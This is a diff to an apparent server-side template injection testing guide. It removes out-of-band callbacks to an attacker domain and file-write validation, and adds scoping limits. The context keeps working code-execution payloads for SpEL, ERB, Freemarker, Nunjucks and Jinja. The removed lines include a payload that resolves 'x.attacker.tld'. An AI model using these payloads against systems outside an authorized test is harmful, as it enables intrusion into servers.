@@ -70,7 +70,7 @@ Secondary signals: error message text (engine name in stack trace), comment-synt
 When output isn't reflected:
 
 - **Time-based**: payload that triggers a sleep on the host language (`{{''.__class__.__mro__[1].__subclasses__()[<idx>](...)}}` for Jinja, `${T(java.lang.Thread).sleep(5000)}` for SpEL, `<%= sleep(5) %>` for ERB)
-- **OAST**: payload that performs a DNS lookup or HTTP fetch to attacker infrastructure (`{{request.application.__globals__.__builtins__.__import__('socket').gethostbyname('x.attacker.tld')}}`)
+- **Callback**: a DNS lookup or HTTP fetch, only if the signed rules name a receiver, and only to it. Never use a public callback service
 - **Length / ETag diff**: payload whose evaluation changes the body length, even if the value isn't directly visible
 
 ## Key Vulnerabilities
@@ -105,7 +105,7 @@ ${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('id').getInputStr
 ${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec('id').getInputStream())}
 ```
 
-The first form confirms execution (rendered Process object proves the call ran); the Scanner form is universally available; the `IOUtils` form is shorter when Apache Commons IO is on the classpath. For blind contexts, validate via OAST or sleep.
+The first form confirms execution (rendered Process object proves the call ran); the Scanner form is universally available; the `IOUtils` form is shorter when Apache Commons IO is on the classpath. For blind contexts, validate via a short sleep.
 
 Freemarker's `freemarker.template.utility.Execute` is the canonical RCE gadget when not denylisted, and unlike `Runtime.exec` it returns the command output as a string directly:
 
@@ -157,7 +157,7 @@ Direct Ruby evaluation — backticks are the shortest path that *reflects* comma
 <%= system('id') %>
 ```
 
-The first three render the command's stdout into the response. `system('id')` returns `true`/`false` and prints the command output to the *server's* stdout, not the HTTP body — useful for confirming execution succeeded but not for capturing output. Pair with OAST or a side-effect (file write, DNS lookup) when the response doesn't reflect anything.
+The first three render the command's stdout into the response. `system('id')` returns `true`/`false` and prints the command output to the *server's* stdout, not the HTTP body — useful for confirming execution succeeded but not for capturing output. When the response doesn't reflect anything, compare a short sleep against none.
 
 Haml is the same risk surface in different syntax. `instance_eval` / `class_eval` chained off any reachable object becomes RCE.
 
@@ -230,14 +230,14 @@ Handlebars itself is harder (default helpers are restricted), but custom helpers
 4. **Probe sandbox state** — try `{{self}}`, `{{config}}`, `{{request}}`, `{{cycler}}` (Jinja); `${self}`, `${T(java.lang.Class)}` (Java); `<%= self %>` (Ruby) — reachable globals are the gadget pool
 5. **Enumerate gadgets** — class walk for Python / Node, reflection for Java, `require` chain for Node
 6. **Reach RCE** — pick the shortest gadget chain to a shell-equivalent primitive
-7. **Validate side effects** — DNS callback, file write, sleep — anything observable that proves execution
+7. **Validate side effects** — the output of `id`, or one short sleep against none. Write no file
 
 ## Validation
 
 1. Show evaluated output for two distinct expressions (`{{7*7}}` → `49` and `{{7*8}}` → `56`) to rule out coincidence or hard-coded reflection
 2. Demonstrate object access (`{{self.__class__}}`, `${T(java.lang.Class)}`) confirming runtime reflection
-3. Demonstrate side effect — DNS lookup to attacker-controlled domain, sleep with measurable delta, file written to a known path
-4. For RCE: command output captured in response, file written, or OAST callback containing command output
+3. Without visible output: one short sleep with a measurable delta
+4. For RCE: the output of one command that only reads, captured in the response
 5. Provide minimal payload — the simplest expression that reaches RCE, not the kitchen-sink polyglot
 
 ## False Positives
@@ -265,7 +265,7 @@ Handlebars itself is harder (default helpers are restricted), but custom helpers
 4. SpEL is everywhere in Spring stacks — Thymeleaf, Spring Security expression language, Spring Cloud Gateway routes; the same payload shape (`${T(java.lang.Runtime)...}`) works across all of them
 5. EJS / Nunjucks are common in Express / Koa apps — `require('child_process').execSync('id')` if `require` is in scope (EJS), or escape via `range.constructor("return require('child_process')...")()` for Nunjucks; `process.mainModule.require(...)` is the older form, deprecated since Node 14
 6. Sandbox escapes are usually one indirection away — `attr` lookup, constructor traversal, MRO walk; most "sandboxed" environments still reach the runtime if you go through attribute access instead of direct reference
-7. Output not reflected? Time-based and OAST work as well as for SQLi — `${T(java.lang.Thread).sleep(5000)}` for SpEL, `{{cycler.__init__.__globals__.__import__('time').sleep(5)}}` (or the `request.application.__globals__.__builtins__` walk in Flask) for Jinja — bare `__import__` is not in the template namespace and will raise `UndefinedError`
+7. Output not reflected? Time-based works as well as for SQLi — `${T(java.lang.Thread).sleep(5000)}` for SpEL, `{{cycler.__init__.__globals__.__import__('time').sleep(5)}}` (or the `request.application.__globals__.__builtins__` walk in Flask) for Jinja — bare `__import__` is not in the template namespace and will raise `UndefinedError`
 8. Email previews and PDF generators are gold mines — they're often built on the same engine as the public site but exposed to less-validated input flows
 
 ## Summary
